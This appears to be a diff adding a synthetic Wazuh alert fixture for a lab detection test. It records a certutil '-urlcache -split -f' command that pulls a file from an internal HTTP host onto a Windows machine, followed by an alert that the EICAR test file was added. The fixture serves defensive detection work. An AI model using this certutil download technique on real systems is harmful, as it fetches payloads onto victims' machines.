@@ -1,0 +1,82 @@
+[
+ {
+  "_synthetic": true,
+  "timestamp": "2026-11-29T10:30:00.000+0000",
+  "rule": {
+   "level": 3,
+   "description": "FWD: process create C:\\Windows\\System32\\certutil.exe",
+   "id": "100200",
+   "groups": [
+    "sysmon",
+    "sysmon_event1",
+    "fwd_fastapi"
+   ]
+  },
+  "agent": {
+   "id": "002",
+   "name": "WIN-VICTIM01",
+   "ip": "10.20.0.10"
+  },
+  "manager": {
+   "name": "wazuh-mgr"
+  },
+  "id": "1795948200.000094",
+  "decoder": {
+   "name": "windows_eventchannel"
+  },
+  "location": "EventChannel",
+  "data": {
+   "win": {
+    "system": {
+     "providerName": "Microsoft-Windows-Sysmon",
+     "eventID": "1",
+     "systemTime": "2026-11-29T10:30:00.0000000Z",
+     "computer": "WIN-VICTIM01.lab.local",
+     "channel": "Microsoft-Windows-Sysmon/Operational"
+    },
+    "eventdata": {
+     "image": "C:\\Windows\\System32\\certutil.exe",
+     "commandLine": "certutil.exe -urlcache -split -f http://10.30.0.5:8080/payload.txt C:\\Users\\Public\\Downloads\\eicar.com",
+     "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "user": "WIN-VICTIM01\\jdoe",
+     "hashes": "SHA1=1111111111111111111111111111111111111111,MD5=22222222222222222222222222222222,SHA256=0000000000000000000000000000000000000000000000000000000000000000,IMPHASH=33333333333333333333333333333333",
+     "processGuid": "{00000000-0000-0000-0000-000000000000}",
+     "integrityLevel": "High"
+    }
+   }
+  }
+ },
+ {
+  "_synthetic": true,
+  "timestamp": "2026-11-29T10:30:02.000+0000",
+  "rule": {
+   "level": 5,
+   "description": "File added to the system.",
+   "id": "554",
+   "groups": [
+    "ossec",
+    "syscheck",
+    "syscheck_entry_added",
+    "syscheck_file"
+   ]
+  },
+  "agent": {
+   "id": "002",
+   "name": "WIN-VICTIM01",
+   "ip": "10.20.0.10"
+  },
+  "manager": {
+   "name": "wazuh-mgr"
+  },
+  "id": "1795948202.000095",
+  "location": "syscheck",
+  "syscheck": {
+   "path": "c:\\users\\public\\downloads\\eicar.com",
+   "event": "added",
+   "sha256_after": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+   "size_after": "68",
+   "uname_after": "jdoe",
+   "mode": "realtime"
+  }
+ }
+]
